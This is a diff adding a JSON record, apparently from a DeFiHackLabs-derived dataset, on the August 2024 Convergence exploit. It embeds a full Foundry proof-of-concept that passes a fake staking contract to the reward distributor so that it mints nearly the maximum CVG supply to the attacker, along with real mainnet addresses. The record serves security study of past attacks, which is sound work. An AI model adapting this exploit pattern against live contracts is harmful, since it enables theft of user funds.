@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240801_convergence",
+  "slug": "convergence_incorrectinputv",
+  "vuln_type": "Incorrect input validation",
+  "protocol_name": "Convergence",
+  "attack_date": "2024-08-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Convergence - Incorrect input validation - Lost: ~200K USD - Lost: ~200K USD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo -- Total Lost : ~200k USD\n// TX : https://etherscan.io/tx/0x636be30e58acce0629b2bf975b5c3133840cd7d41ffc3b903720c528f01c65d9\n// Original Attacker: https://etherscan.io/address/0x03560a9d7a2c391fb1a087c33650037ae30de3aa\n// Original Attack Contract : https://etherscan.io/address/0xee45384d4861b6fb422dfa03fbdcc6e29d7beb69\n// GUY : https://x.com/DecurityHQ/status/1819030089012527510\n\ninterface ICommonStruct {\n    struct TokenAmount {\n        IERC20 token;\n        uint256 amount;\n    }\n}\n\ninterface ICvxStakingPositionService {\n    function claimCvgCvxMultiple(\n        address account\n    ) external returns (uint256, ICommonStruct.TokenAmount[] memory);\n}\n\ninterface ICvxRewardDistributor {\n    function claimMultipleStaking(\n        ICvxStakingPositionService[] calldata claimContracts,\n        address _account,\n        uint256 _minCvgCvxAmountOut,\n        bool _isConvert,\n        uint256 cvxRewardCount\n    ) external;\n}\n\ninterface ICurveTwocryptoOptimized {\n    function exchange(uint256 i, uint256 j, uint256 dx, uint256 min_dy, address receiver) external returns (uint256);\n}\n\ncontract ContractTest is Test {\n    ICvxRewardDistributor cvxRewardDistributor = ICvxRewardDistributor(0x2b083beaaC310CC5E190B1d2507038CcB03E7606);\n    IERC20 CVG = IERC20(0x97efFB790f2fbB701D88f89DB4521348A2B77be8);\n    ICurveTwocryptoOptimized CVGETH = ICurveTwocryptoOptimized(0x004C167d27ADa24305b76D80762997Fa6EB8d9B2);\n    ICurveTwocryptoOptimized CVGFRAX = ICurveTwocryptoOptimized(0xa7B0E924c2dBB9B4F576CCE96ac80657E42c3e42);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 20_434_450 - 1);\n    }\n\n    function testExploit() external {\n        Mock mock = new Mock();\n\n        ICvxStakingPositionService[] memory claimContracts = new ICvxStakingPositionService[](1);\n        claimContracts[0] = ICvxStakingPositionService(address(mock));\n\n        CVG.totalSupply();\n\n        cvxRewardDistributor.claimMultipleStaking(claimContracts, address(this), 1, true, 1);\n\n        uint256 cvg_bal = CVG.balanceOf(address(this));\n\n        emit log_named_decimal_uint(\"[End] Attacker CVG balance after exploit\", cvg_bal, 18);\n    }\n\n    receive() external payable {}\n}\n\ncontract Mock {\n    IERC20 CVG = IERC20(0x97efFB790f2fbB701D88f89DB4521348A2B77be8);\n\n    function claimCvgCvxMultiple(\n        address account\n    ) external returns (uint256, ICommonStruct.TokenAmount[] memory) {\n        ICommonStruct.TokenAmount[] memory tokenAmount = new ICommonStruct.TokenAmount[](0);\n\n        return (type(uint256).max - CVG.totalSupply(), tokenAmount);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-08/Convergence_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~200K USD"
+  }
+}
